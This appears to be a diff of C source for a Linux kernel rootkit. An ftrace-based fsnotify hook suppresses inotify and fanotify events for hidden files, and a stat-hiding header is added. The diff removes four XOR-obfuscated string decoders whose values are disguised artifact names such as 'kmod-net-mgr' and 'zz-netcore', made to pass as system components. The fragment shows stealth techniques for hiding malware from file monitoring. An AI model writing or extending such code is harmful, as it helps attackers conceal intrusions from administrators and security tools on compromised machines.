@@ -8,6 +8,7 @@
 #include "../include/core.h"
 #include "../ftrace/hook_helper.h"
 #include "../include/hiding_directory_def.h"
+#include "../include/hiding_stat.h"
 
 /*
  * fsnotify hook — suppress inotify/fanotify events for hidden files.
@@ -33,30 +34,6 @@
 static int (*orig_fsnotify)(__u32, const void *, int,
                             struct inode *, const struct qstr *,
                             struct inode *, u32);
-static notrace const char *nch_paf_3(void) {
-    static unsigned char buf[] = {0x6f,0x63,0x77,0x38,0x36,0x31,0x77,0x39,0x3b,0x39,0x32,0x3f,0x77,0x29,0x23,0x34,0x39,0x00};
-    static bool decoded;
-    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
-    return (const char *)buf;
-}
-static notrace const char *nch_paf_4(void) {
-    static unsigned char buf[] = {0x6f,0x63,0x77,0x38,0x36,0x31,0x77,0x39,0x3b,0x39,0x32,0x3f,0x74,0x29,0x32,0x00};
-    static bool decoded;
-    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
-    return (const char *)buf;
-}
-static notrace const char *nch_paf_5(void) {
-    static unsigned char buf[] = {0x20,0x20,0x77,0x34,0x3f,0x2e,0x39,0x35,0x28,0x3f,0x00};
-    static bool decoded;
-    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
-    return (const char *)buf;
-}
-static notrace const char *nch_paf_6(void) {
-    static unsigned char buf[] = {0x31,0x37,0x35,0x3e,0x77,0x34,0x3f,0x2e,0x77,0x37,0x3d,0x28,0x00};
-    static bool decoded;
-    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
-    return (const char *)buf;
-}
 
 
 /*
